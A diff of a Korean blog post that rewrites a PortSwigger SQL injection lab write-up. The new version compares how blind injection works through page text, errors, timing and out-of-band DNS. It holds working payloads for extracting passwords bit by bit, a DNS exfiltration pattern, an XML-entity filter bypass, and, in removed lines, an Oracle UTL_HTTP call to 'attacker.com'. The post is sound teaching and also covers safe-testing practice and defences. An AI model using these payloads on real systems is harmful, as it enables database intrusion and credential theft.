@@ -1,8 +1,8 @@
 +++
 date = '2026-05-27T15:23:15+09:00'
 draft = false
-title = '[Lab] PortSwigger - SQL Injection 토픽 정리 및 실습'
-summary = "SQL Injection의 정의와 진단 방법, 서비스 가용성을 고려한 안전한 진단 전략, 그리고 취약점이 발생하는 쿼리 지점별 유형을 정리한 자료"
+title = '[Lab] PortSwigger SQL Injection - 응답 신호에 따른 데이터 추출 분석'
+summary = "PortSwigger SQL Injection 16문제에서 결과가 화면에 나오지 않을 때 비밀번호를 알아낸 신호를 비교하고, 실제 서비스에서 안전하게 확인하는 입력을 정리"
 toc = true
 tags = ["SQL Injection", "PortSwigger", "Database"]
 aliases = ['/note/note-portswigger---sql_injection-토픽-정리-및-실습/']
@@ -12,165 +12,215 @@ aliases = ['/note/note-portswigger---sql_injection-토픽-정리-및-실습/']
 
 ## 들어가며
 
-PortSwigger Web Security Academy는 웹 해킹 주제별로 개념 설명과 실습 랩(Lab)을 제공하는 학습 플랫폼이다.  
-SQL Injection, XSS, CSRF 같은 기초적인 기법부터 HTTP Request Smuggling, OAuth, JWT 등 상대적으로 고급 기법까지 폭넓은 토픽을 다룬다.
+SQL Injection을 처음 배우면 보통 입력한 쿼리의 결과가 화면에 그대로 나오는 예제부터 풀게 된다.  
+PortSwigger의 [상품 카테고리 문제](/write-up/portswigger/sql-injection/write-up-portswigger---sql-injection-union-attack-retrieving-data-from-other-tables/)에서도 필터에 `' UNION SELECT username,password FROM users--`를 넣으면 상품이 나오던 자리에 모든 계정의 비밀번호가 나온다.
 
-![image.png](images/image.png)
-*https://portswigger.net/web-security*
+그런데 [SQL Injection 문제 16개](/write-up/portswigger/sql-injection/) 중 일곱 개는 입력이 들어가는 곳이 `TrackingId` 쿠키다. 방문자를 기록하는 데만 쓰이는 값이라, 쿼리가 무엇을 조회했는지는 화면 어디에도 나오지 않는다.  
+이 중 다섯 문제에서 관리자의 비밀번호를 끝까지 알아낸다.
 
-이 글에서는 그중 SQL Injection의 기본 정의와 진단 방법, 실제 진단 시 참고하기 좋은 치트시트, 그리고 취약점이 발생하는 쿼리 지점별 유형을 정리한다.  
-유형별 Lab 풀이는 별도의 Write-up으로 정리했으며, 본문 마지막에서 연결한다.
-
----
-
-## SQL Injection이란?
-
-SQL Injection은 공격자가 애플리케이션이 데이터베이스에 전달하는 쿼리를 조작할 수 있는 취약점이다.  
-이를 통해 의도된 범위를 벗어난 데이터를 조회하거나, 인증을 우회하거나, 데이터를 변조하는 등 다양한 공격으로 이어질 수 있다.
-
-경우에 따라서는 공격을 확장하여 데이터베이스 서버나 백엔드 인프라를 손상시킬 수 있으며, 이를 통해 서비스 거부(DoS)로 이어지기도 한다.
+> 결과를 볼 수 없는데, 비밀번호는 무엇을 보고 알아낸 걸까?
 
 ---
 
-## SQL Injection 진단 방법
+## 결과가 화면에 나온다면
 
-SQL Injection을 진단할 때 일반적으로 사용하는 테스트는 다음과 같다.
+비교를 위해 결과가 보이는 경우부터 보면, 여기서 할 일은 원래 쿼리의 결과에 내 쿼리의 결과를 붙이는 것이다.
 
-### 구문 오류 유발
+`UNION`은 두 쿼리의 컬럼 수와 자료형이 맞아야 하므로 [컬럼이 몇 개인지](/write-up/portswigger/sql-injection/write-up-portswigger---sql-injection-union-attack-determining-the-number-of-columns-returned-by-the-query/), [그중 문자열이 들어가는 컬럼은 어디인지](/write-up/portswigger/sql-injection/write-up-portswigger---sql-injection-union-attack-finding-a-column-containing-text/)를 먼저 찾는다. 테이블 이름을 모르면 [`information_schema`에서 찾고](/write-up/portswigger/sql-injection/write-up-portswigger---sql-injection-attack-listing-the-database-contents/), 문자열 컬럼이 하나뿐이면 [`username||':'||password`처럼 합쳐서](/write-up/portswigger/sql-injection/write-up-portswigger---sql-injection-union-attack-retrieving-multiple-values-in-a-single-column/) 꺼낸다.  
+준비가 끝나면 비밀번호는 요청 한 번에 나온다.
 
-`'` 문자를 삽입하고 오류나 그 밖의 이상 응답이 발생하는지 확인한다.  
-`'`, `"`, `')`, `';` 등을 삽입해 쿼리 구조를 변형시키고, 그 결과 응답이 어떻게 달라지는지 분석한다.
+`TrackingId` 쿠키에도 같은 `UNION` 구문을 넣을 수는 있다. 하지만 결과가 화면에 나오지 않으니 성공했는지조차 알 수 없다.
 
-### SQL 전용 구문 삽입
+---
 
-문자열 연결 연산이나 산술 연산식을 추가해, 삽입한 연산이 서버에서 실제로 평가되는지 확인한다.  
-예를 들어 Oracle·PostgreSQL은 `Ap'||'ple`, MySQL은 `CONCAT('Ap','ple')`, Microsoft SQL Server는 `Ap'+'ple` 형태로 문자열을 연결한다. `10-0` 과 같은 산술식을 넣어 값이 계산되는지 확인하는 방법도 있다.
+## `Welcome back`이 사라진다
 
-> `'+'` 는 Microsoft SQL Server의 문자열 연결 연산자이며, MySQL에서는 산술 연산으로 처리되므로 혼동하지 않도록 주의한다. DB별 문자열 연결 문법은 뒤의 치트시트에서 다시 정리한다.
-
-### Boolean 구문 삽입
-
-`OR`, `AND` 같은 Boolean 구문을 주입해 응답 차이를 살펴본다.  
-예를 들어 `' AND '1'='1` 과 같은 조건식을 주입해, 조건식이 참·거짓으로 평가되어 응답이 달라지는지 분석한다.
-
-### 시간 지연 유발
-
-시간 지연을 발생시키는 구문을 삽입해 응답 시간의 변화를 확인한다.  
-MySQL은 `SLEEP(1)`, PostgreSQL은 `pg_sleep(1)`, Microsoft SQL Server는 `WAITFOR DELAY '0:0:1'`, Oracle은 `dbms_pipe.receive_message(('a'),1)` 등 DB별 지연 구문을 사용한다.
-
-### 외부 네트워크 요청 유발 (OAST)
-
-외부 네트워크 요청을 발생시키는 구문을 삽입해 실제로 통신이 발생하는지 확인한다.  
-예를 들어 Oracle에서는 다음과 같은 구문으로 OAST(Out-of-band Application Security Testing)를 수행할 수 있다.
+[첫 번째 쿠키 문제](/write-up/portswigger/sql-injection/write-up-portswigger---blind-sql-injection-with-conditional-responses/)의 화면에는 `Welcome back`이라는 문구가 있다. 쿠키 값 뒤에 다음 두 조건을 하나씩 붙여 보면 이 문구가 달라진다.
 
 ```sql
-SELECT UTL_HTTP.REQUEST('http://attacker.com') FROM DUAL
-SELECT UTL_INADDR.GET_HOST_ADDRESS('my-collaborator-id.com') FROM DUAL
+SELECT … WHERE id = '<tracking-id>' AND '1'='1'   -- Welcome back 표시
+SELECT … WHERE id = '<tracking-id>' AND '1'='2'   -- 문구가 사라짐
 ```
 
----
+조건이 참이면 조회된 행이 있어서 문구가 나오고, 거짓이면 행이 없어서 사라진다. 조회한 값은 볼 수 없지만, 내가 적은 조건이 맞는지는 알 수 있게 된 것이다.
 
-## 안전한 진단을 위한 전략
+나는 실제 진단에서도 결과가 보이지 않으면 이 차이부터 확인한다. 두 요청은 조건 하나만 다르므로, 응답이 다르다면 입력한 조건이 쿼리 안에서 계산되었다고 볼 수 있다.
 
-실제 진단에서는 서비스의 가용성을 해치지 않는 것이 무엇보다 중요하다.  
-따라서 쿼리 구조를 파괴하지 않으면서 논리적 동작만 검증할 수 있는 Safe Payload 전략이 필요하다.
+그런데 얻을 수 있는 답이 참과 거짓뿐이라면 비밀번호의 글자는 어떻게 알아낼까?
 
-대표적인 Aggressive Payload인 `OR 1=1 --` 를 예로 들면, DB Full Scan을 유발하고 데이터 양이 많은 실무 환경에서는 DB Lock이나 DoS 같은 서비스 장애로 이어질 수 있다.  
-CTF 페이로드에 자주 등장하는 주석 역시 쿼리의 뒷부분을 강제로 무시하게 만들어, `LIMIT`이나 `ORDER BY` 같은 구문이 사라지면서 애플리케이션 장애를 유발할 수 있다.
+글자도 컴퓨터 안에서는 0과 1로 저장된다. 비밀번호의 첫 글자를 문자 코드로 바꾸고, 그 코드의 각 비트가 `1`인지 한 번씩 확인하면 된다.
 
-따라서 주석을 사용하지 않고 괄호 등을 닫아 원본 쿼리의 문법을 유지하거나, 앞서 설명한 문자열 연결 연산(`a'||'b`)이나 Boolean 데이터 범위 축소(`AND '1'='1`) 등을 활용해 논리적이고 비파괴적인 구문으로 진단을 수행하는 것이 중요하다.
+```sql
+SUBSTRING(ASCII(SUBSTR((SELECT password FROM users
+  WHERE username='administrator'), 1, 1))::bit(8)::text, 1, 1) = '1'
+```
 
----
-
-## SQL Injection이 발생하는 여러 쿼리 지점
-
-대부분의 SQL Injection 취약점은 `SELECT` 쿼리의 `WHERE` 절에서 발생하며, 가장 익숙한 유형이기도 하다.  
-하지만 SQL Injection은 쿼리 내의 어느 위치든, 어떤 쿼리 유형이든 발생할 수 있다. 자주 발생하는 지점은 다음과 같다.
-
-### UPDATE 구문
-
-회원 정보 수정, 비밀번호 변경, 게시글 수정 등의 기능에서 주로 발생하며, `SET` 절과 `WHERE` 절 모두 취약할 수 있다.  
-예를 들어 회원 수정 기능에서 `hacker@example.com', role='admin` 과 같은 페이로드를 입력하면 이메일과 함께 `role`까지 변경할 수 있다.
-
-이때 주석을 잘못 사용하거나 `OR 1=1` 같은 Aggressive Payload를 사용하면, DB의 모든 사용자 계정이 한꺼번에 변경되는 등의 사고로 이어질 수 있다.
-
-### INSERT 구문
-
-회원가입, 게시글 작성, 로그 저장 등 데이터를 삽입하는 기능에서 주로 발생하며, 삽입 과정에 Subquery를 실행시켜 정보를 탈취할 수 있다.  
-예를 들어 User Name 입력란에 `'||(SELECT version())||'` 같은 페이로드를 삽입하면, 생성된 계정의 User Name에 `PostgreSQL 14.1...` 과 같은 Subquery 결과가 삽입되도록 만들 수 있다.
-
-### SELECT - 테이블·컬럼 이름
-
-게시판 검색 조건이나 정렬 대상 컬럼을 동적으로 바꾸는 기능에서 자주 발생한다.  
-테이블이나 컬럼 이름은 `?` 바인딩이 불가능해 Prepared Statement가 적용되지 않는 영역이며, 이 때문에 개발자가 `+` 등의 문자열 연결로 쿼리를 구성하는 경우가 많다.  
-예를 들어 검색 대상 컬럼을 입력받는 위치에 `password` 를 삽입해 의도하지 않은 정보를 노출시키거나, 쿼리를 직접 완성시켜 SQL Injection을 수행할 수 있다. 테이블 이름 역시 같은 맥락에서 공격 대상이 된다.
-
-### SELECT - ORDER BY
-
-게시판 목록에서 "최신순", "이름순", "조회순" 등을 선택할 때 발생하며, 주로 Boolean-Based나 Time-Based 공격을 수행한다.  
-예를 들어 `(CASE WHEN (SELECT 1=1) THEN price ELSE name END)` 과 같은 `CASE` 문을 활용하면, 조건식의 참·거짓에 따라 정렬 순서가 달라지도록 만들어 Boolean-Based SQL Injection을 수행할 수 있다.
+이 문제에서 여덟 번의 응답을 순서대로 적으면 `00110100`이고, 문자 코드로 52, 즉 `4`다. 같은 일을 글자마다 반복하면 `4q70yklv71ucgm68801i`가 완성된다.
 
 ---
 
-## SQL Injection 치트시트
+## 화면이 똑같다면 오류를 일으킨다
 
-SQL Injection은 DB 종류별로 문법이 조금씩 다르다. 진단 시 자주 사용하는 핵심 구문을 정리하면 다음과 같다.
+[다음 문제](/write-up/portswigger/sql-injection/write-up-portswigger---blind-sql-injection-with-conditional-errors/)에는 `Welcome back`이 없다. 조건이 참이든 거짓이든 화면이 같아서 앞의 방법을 쓸 수 없다. 대신 쿼리에서 오류가 나면 `Internal Server Error`가 나온다.
 
-| 구분        | Oracle                               | Microsoft                   | PostgreSQL                | MySQL                     |
-| ----------- | ------------------------------------ | --------------------------- | ------------------------- | ------------------------- |
-| 문자열 연결 | `'foo'\|\|'bar'`                     | `'foo'+'bar'`               | `'foo'\|\|'bar'`          | `CONCAT('foo','bar')`     |
-| 부분 문자열 | `SUBSTR('foobar',4,2)`               | `SUBSTRING('foobar',4,2)`   | `SUBSTRING('foobar',4,2)` | `SUBSTRING('foobar',4,2)` |
-| 주석        | `--comment`                          | `--comment` / `/*comment*/` | `--comment`               | `#comment`                |
-| 버전 조회   | `SELECT banner FROM v$version`       | `SELECT @@version`          | `SELECT version()`        | `SELECT @@version`        |
-| 시간 지연   | `dbms_pipe.receive_message(('a'),1)` | `WAITFOR DELAY '0:0:1'`     | `pg_sleep(1)`             | `SLEEP(1)`                |
+그렇다면 조건이 거짓일 때만 오류가 나게 만들면 된다.
 
-PortSwigger의 [SQL Injection Cheat Sheet](https://portswigger.net/web-security/sql-injection/cheat-sheet)에서 DB별 문법을 더 자세히 확인할 수 있다.
+```sql
+' AND 1=(CASE WHEN <조건> THEN 1 ELSE 1/0 END) OR 'foo'='
+```
 
----
+`<조건>`이 참이면 정상 화면이, 거짓이면 0으로 나누면서 오류 화면이 나온다. 없던 신호를 직접 만들어 낸 셈이고, 비밀번호를 읽는 방법은 앞과 같다.
 
-## SQL Injection 대응 방안
-
-앞서 다룬 "안전한 진단을 위한 전략"이 진단자가 서비스 가용성을 해치지 않기 위한 관점이었다면, 이 절은 취약점 자체를 제거하기 위한 개발·방어 관점의 대응이다.
-
-- **Parameterized Query(Prepared Statement) 사용**: 가장 근본적이고 효과적인 대응이다. 쿼리의 구조를 먼저 고정하고 사용자 입력은 파라미터(데이터)로만 전달하므로, 입력이 아무리 조작되어도 쿼리 구문으로 해석되지 않는다. 문자열 연결로 쿼리를 조립하는 방식을 지양하는 것이 핵심이다.
-- **식별자는 화이트리스트로 검증**: 테이블·컬럼 이름이나 `ORDER BY` 정렬 방향처럼 `?` 바인딩이 불가능한 위치는 Parameterized Query로 보호되지 않는다. 이런 값은 반드시 미리 정의된 허용 목록(Whitelist)과 비교해, 목록에 없는 값은 거부해야 한다.
-- **최소 권한 원칙(Least Privilege)**: 애플리케이션이 사용하는 DB 계정에 필요한 최소한의 권한만 부여한다. 그러면 Injection이 발생하더라도 조회·변조 가능한 범위가 제한되어 피해를 줄일 수 있다.
-- **입력값 검증(심층 방어)**: 예상되는 형식(자료형·길이·문자 집합)을 기준으로 입력을 검증한다. 다만 필터링이나 이스케이프만으로는 우회 가능성이 있으므로, 단독 방어책이 아니라 Parameterized Query를 보완하는 심층 방어(Defense in Depth)로 취급해야 한다.
-- **상세 오류 메시지 노출 제한**: DB 오류를 사용자에게 그대로 반환하지 않고 일반화된 오류로 처리한다. 오류 내용이 노출되면 DBMS 종류 추정이나 Error-Based Blind SQL Injection의 신호로 악용될 수 있다.
-
-핵심은 **Parameterized Query로 쿼리 구조와 데이터를 분리**하는 것이며, 나머지 항목은 이를 보완하는 심층 방어에 해당한다.
+이때는 어떤 DB인지도 오류 유무로 알아낸다. `'||'`를 넣어도 오류가 없으면 `||`로 문자열을 잇는 DB이고, `FROM dual`까지 오류 없이 실행되어 Oracle로 판단했다.
 
 ---
 
-## 실습
+## 오류 메시지에 값이 실릴 때
 
-PortSwigger Web Security Academy의 SQL Injection 랩을 유형별로 풀어 정리했다.  
-각 랩의 상세 풀이는 Write-up으로 별도 정리했으며, 아래는 유형별 개요다.
+오류 메시지의 내용까지 화면에 나온다면 이야기가 달라진다. [Visible error 문제](/write-up/portswigger/sql-injection/write-up-portswigger---visible-error-based-sql-injection/)에서 비밀번호를 정수로 바꾸게 하면, DB는 바꾸지 못한 값을 메시지에 적어서 돌려준다.
 
-| 유형                          | 대표 Lab                                         | 난이도       |
-| ----------------------------- | ------------------------------------------------ | ------------ |
-| 기본 (WHERE 절 / 로그인 우회) | WHERE clause data retrieval                      | APPRENTICE   |
-| DB 정보 수집                  | querying the database type and version           | PRACTITIONER |
-| UNION 기반                    | UNION attack - retrieving data from other tables | PRACTITIONER |
-| Blind - Boolean / Error       | conditional responses / conditional errors       | PRACTITIONER |
-| Blind - Time / OAST           | time delays / out-of-band interaction            | PRACTITIONER |
-| 필터 우회                     | filter bypass via XML encoding                   | PRACTITIONER |
+```text
+ERROR: invalid input syntax for type integer: "nohuxbh28xyke7cjuyrc"
+```
 
-전체 풀이는 [Write-up 아카이브](/write-up/)에서 확인할 수 있다.
+처음부터 이렇게 나온 것은 아니다. 아이디와 비밀번호를 함께 꺼내는 구문을 넣자 메시지가 길이 제한에 걸려 중간에서 잘렸고, 구문을 줄여도 마찬가지였다. 결국 `TrackingId`의 원래 값까지 지우고 나서야 비밀번호가 끝까지 나왔다.
+
+```sql
+' OR 1=(SELECT password FROM users LIMIT 1)::int--
+```
+
+앞의 두 문제에서는 글자마다 여덟 번씩 요청했는데, 여기서는 한 번에 전부 나왔다. 그 차이가 얼마나 되는지 보기 위해 취약한 쿼리와 비밀번호는 그대로 두고, 응답에서 볼 수 있는 것만 바꿔 요청 수를 세었다.
+
+| 응답에서 볼 수 있는 것 | 비밀번호 20자를 얻는 데 든 요청 |
+| --- | --- |
+| 조회한 결과 | 1 |
+| 오류 메시지 | 1 |
+| 문구가 있는지 없는지 | 168 |
+| 오류가 났는지 안 났는지 | 168 |
+| 응답에 걸린 시간 | 168 |
+
+*PostgreSQL 16에서 같은 쿼리로 비교한 결과. 168은 20자 × 8비트에, 더 읽을 글자가 없음을 확인하는 8번을 더한 값이다.*
+
+모두 같은 비밀번호를 얻었다. 값이 응답에 실리면 한 번으로 끝나고, 참과 거짓만 드러나면 비트 수만큼 요청해야 한다.
+
+---
+
+## 오류도 나지 않으면 시간을 잰다
+
+표의 마지막 줄은 [응답 시간을 이용하는 문제](/write-up/portswigger/sql-injection/write-up-portswigger---blind-sql-injection-with-time-delays-and-information-retrieval/)에서 가져온 것이다. 이 문제에서는 조건이 거짓이어도, 쿼리에 오류가 나도 화면이 같다.  
+하지만 서버가 쿼리가 끝나기를 기다렸다가 응답하므로, `pg_sleep()`으로 [쿼리를 늦추면 응답도 늦게 온다](/write-up/portswigger/sql-injection/write-up-portswigger---blind-sql-injection-with-time-delays/).
+
+```sql
+'||(CASE WHEN (<조건>) THEN pg_sleep(0.3) ELSE pg_sleep(0) END)--
+```
+
+여기서는 지연을 얼마로 할지가 문제였다. 이 문제의 비밀번호에는 참인 비트가 74개 있어서, 10초씩 늦추면 기다리는 시간만 12분이 넘는다.  
+그렇다고 무작정 줄이면 원래의 응답 시간과 구분되지 않는다. 대상 서버가 해외에 있어서 아무것도 하지 않아도 평균 1.1초가 걸렸다. 그래서 0.3초만 늦추고, 1.3초를 넘으면 참으로 판단했다.
+
+문구나 오류는 요청을 다시 보내도 같은 결과가 나오지만, 시간은 네트워크 상태에 따라 매번 달라진다. 실제 진단에서 이 방법을 쓴다면 같은 조건을 여러 번 보내 차이가 반복되는지 확인해야 한다.
+
+---
+
+## 응답이 쿼리를 기다리지 않는다면
+
+[다음 문제](/write-up/portswigger/sql-injection/write-up-portswigger---blind-sql-injection-with-out-of-band-interaction/)에서는 시간도 쓸 수 없다. 쿼리가 응답과 따로 실행되어서, 쿼리가 오래 걸려도 응답은 바로 온다.
+
+응답에 아무것도 나타나지 않는다면 응답이 아닌 곳에서 확인해야 한다. DB 서버가 내가 볼 수 있는 외부 서버로 요청을 보내게 하는 방법이다.
+
+먼저 webhook.site 주소로 PostgreSQL과 Oracle의 구문을 하나씩 시도했지만 둘 다 요청이 오지 않았다. 문제의 안내를 다시 읽어 보니, 다른 곳을 공격하는 데 쓰이지 않도록 방화벽이 외부 통신을 막고 있었고 Burp Collaborator 서버만 허용되어 있었다. 주소를 Collaborator로 바꾸고 Oracle의 XML 기능으로 외부 주소를 읽게 하자 DNS 요청이 도착했다.
+
+요청이 오지 않은 이유가 쿼리에 있지 않았던 것이다. 실제 서비스에서도 DB 서버의 외부 통신을 막아 두는 경우가 있으므로, 요청이 오지 않았다는 결과만으로 취약하지 않다고 판단하기는 어렵다.
+
+외부 요청이 가능하면 값도 함께 내보낼 수 있다. [마지막 쿠키 문제](/write-up/portswigger/sql-injection/write-up-portswigger---blind-sql-injection-with-out-of-band-data-exfiltration/)에서는 조회할 도메인 앞에 비밀번호를 붙인다.
+
+```text
+<administrator의 비밀번호>.<collaborator-id>.oastify.com
+```
+
+DB 서버가 이 도메인을 찾으려고 보낸 DNS 요청에 비밀번호가 그대로 들어 있다. 앞의 표로 보면 다시 한 번에 끝나는 쪽이다.
+
+---
+
+## `Attack detected`가 나온다면
+
+지금까지는 입력은 들어갔는데 결과가 보이지 않는 경우였다. 반대로 결과는 보이는데 입력이 막히는 경우도 있다.
+
+[재고 확인 문제](/write-up/portswigger/sql-injection/write-up-portswigger---sql-injection-with-filter-bypass-via-xml-encoding/)는 상품 번호를 XML로 보내고 재고 수량을 돌려받는다. 번호에 `1-0`을 넣어도 `1`과 같은 수량이 나오므로 값이 쿼리에서 계산되고 있다고 추측할 수 있다. 그런데 `1 AND 1=1`을 넣으면 `Attack detected`가 나온다.
+
+필터는 XML 원문에서 SQL 구문을 찾는다. 하지만 `&#65;`처럼 적은 문자는 필터를 지난 뒤 XML 파서가 `A`로 바꾼다.
+
+```text
+1 AND 1=1
+&#49;&#32;&#65;&#78;&#68;&#32;&#49;&#61;&#49;
+```
+
+필터가 검사할 때는 서로 다른 문자열이지만 쿼리에는 똑같이 들어간다. [XSS Lab](/lab/portswigger-xss/)의 `onclick` 문제에서 `&#39;`가 필터를 지나간 것과 같은 순서다.
+
+---
+
+## 실제 서비스에서는 `OR 1=1`을 넣지 않는다
+
+[첫 문제](/write-up/portswigger/sql-injection/write-up-portswigger---sql-injection-vulnerability-in-where-clause-allowing-retrieval-of-hidden-data/)의 답은 `' OR 1=1 --`이고, [로그인 문제](/write-up/portswigger/sql-injection/write-up-portswigger---sql-injection-vulnerability-allowing-login-bypass/)의 답은 `administrator' --`다. 문제를 풀 때는 가장 먼저 떠오르는 입력이지만, 실제 진단에서는 쓰지 않는다. 보안 교육을 받을 때 배웠고 실무에서도 지키는 원칙이다.
+
+입력이 들어가는 쿼리가 조회 쿼리라는 보장이 없기 때문이다. 회원 1,000명이 있는 테이블에서 이름으로 이메일을 바꾸는 쿼리에 값을 넣어 보면 차이가 분명하다.
+
+| `WHERE name='…'`에 넣은 값 | 바뀐 회원 |
+| --- | --- |
+| `u1` | 1명 |
+| `u1' AND '1'='1` | 1명 |
+| `u1' OR 1=1--` | 1,000명 |
+
+*PostgreSQL 16에서 `UPDATE member SET email=…`을 실행한 결과*
+
+조회 쿼리라고 해도 안심할 수는 없다. 주석은 뒤에 있던 조건과 함께 `LIMIT`까지 지운다. 10건만 가져오던 목록이 테이블 전체를 읽게 되면, 데이터가 많은 서비스에서는 그대로 부하가 된다.
+
+그래서 조건을 넓히는 `OR` 대신 좁히는 `AND`를 쓰고, 뒤를 주석으로 지우는 대신 남는 따옴표의 짝을 맞춘다. 앞의 `Welcome back` 문제도 `' AND <조건> AND '1'='1` 형태로 비밀번호를 끝까지 읽을 수 있다.
+
+16문제에는 나오지 않지만 `WHERE`가 아닌 곳에도 입력이 들어간다. 위치마다 원래 쿼리를 유지하면서 비교할 수 있는 입력은 다음과 같다.
+
+| 입력이 들어간 곳 | 비교할 두 입력 |
+| --- | --- |
+| 문자열 조건 | `값' AND '1'='1` / `값' AND '1'='2` |
+| 숫자 조건 | `1-0` / `1-1` |
+| `ORDER BY` 뒤 | `(CASE WHEN 1=1 THEN name ELSE note END)` / `1=2` |
+| `INSERT` 값 | `a'\|\|'b` / `ab` |
+
+*PostgreSQL 기준. `CASE`에 넣는 두 컬럼은 자료형이 같아야 한다.*
+
+조건에서는 조회 결과가 달라지는지, `ORDER BY`에서는 정렬 순서가 바뀌는지, `INSERT`에서는 둘 다 `ab`로 저장되는지 확인한다.
+
+`ORDER BY`에 들어가는 컬럼 이름은 Prepared Statement의 `?`로 넘길 수 없다. 개발자가 문자열을 직접 이어 붙이기 쉬운 곳이라, 정렬 기능이 있으면 한 번 더 확인해 볼 만하다. 막는 쪽에서는 값은 Prepared Statement로 넘기고, 컬럼 이름과 정렬 방향은 미리 정한 목록에 있는 것만 받아야 한다.
+
+---
+
+## DB마다 다른 문법
+
+같은 방법이라도 DB에 따라 구문이 다르다. [버전을 조회하는 문제](/write-up/portswigger/sql-injection/write-up-portswigger---sql-injection-attack-querying-the-database-type-and-version/)처럼 DB를 먼저 알아야 풀리는 문제도 있어서, 자주 쓴 구문을 모아 두었다.
+
+| 구분 | Oracle | Microsoft | PostgreSQL | MySQL |
+| --- | --- | --- | --- | --- |
+| 문자열 연결 | `'foo'\|\|'bar'` | `'foo'+'bar'` | `'foo'\|\|'bar'` | `CONCAT('foo','bar')` |
+| 부분 문자열 | `SUBSTR('foobar',4,2)` | `SUBSTRING('foobar',4,2)` | `SUBSTRING('foobar',4,2)` | `SUBSTRING('foobar',4,2)` |
+| 주석 | `--comment` | `--comment` / `/*comment*/` | `--comment` | `#comment` / `-- comment` |
+| 버전 조회 | `SELECT banner FROM v$version` | `SELECT @@version` | `SELECT version()` | `SELECT @@version` |
+| 시간 지연 | `dbms_pipe.receive_message(('a'),1)` | `WAITFOR DELAY '0:0:1'` | `pg_sleep(1)` | `SLEEP(1)` |
+
+더 많은 구문은 PortSwigger의 [SQL Injection Cheat Sheet](https://portswigger.net/web-security/sql-injection/cheat-sheet)에 있다.
 
 ---
 
 ## 마치며
 
-이 글에서는 SQL Injection의 정의와 진단 방법, 서비스 가용성을 고려한 안전한 진단 전략, 그리고 취약점이 발생하는 쿼리 지점별 유형을 정리했다.  
-SQL Injection은 가장 오래되고 잘 알려진 웹 취약점이지만, 발생 지점과 DB 종류에 따라 접근 방식이 달라지기 때문에 유형별로 정리해두는 것이 실제 진단에 도움이 된다.
+화면에는 조회한 값이 나오지 않았지만, 쿼리가 참인지 거짓인지에 따라 달라지는 것은 문제마다 하나씩 남아 있었다.  
+문구가 없으면 오류를, 오류가 없으면 시간을, 시간도 쓸 수 없으면 외부로 나가는 요청을 보았다. 참과 거짓만 구분할 수 있으면 나머지는 요청 수의 문제였다.
 
-특히 실무 진단에서는 취약점을 증명하는 것만큼이나 서비스에 영향을 주지 않는 것이 중요하므로, Aggressive Payload와 Safe Payload의 차이를 이해하고 상황에 맞게 선택하는 습관이 필요하다.  
-이 글이 SQL Injection을 학습하거나 진단을 준비하는 과정에서 하나의 참고 자료로 활용되기를 바란다.
+그래서 오류 메시지를 감추는 것만으로는 취약점이 없어지지 않는다. 한 번이면 되던 요청이 168번으로 늘어날 뿐이고, 스크립트로 보내면 몇 분이면 끝난다.  
+진단할 때 화면에 변화가 없다는 것도 여러 신호 중 하나만 확인한 결과다. 오류와 시간, 외부 요청 중 어디까지 확인했는지에 따라 같은 결과라도 뜻이 달라진다.
 
 ---
 
 > 참고자료  
 > https://portswigger.net/web-security/sql-injection  
+> https://portswigger.net/web-security/sql-injection/blind  
 > https://portswigger.net/web-security/sql-injection/cheat-sheet  
-> https://portswigger.net/web-security/sql-injection/blind
+> https://www.postgresql.org/docs/16/functions-datetime.html#FUNCTIONS-DATETIME-DELAY
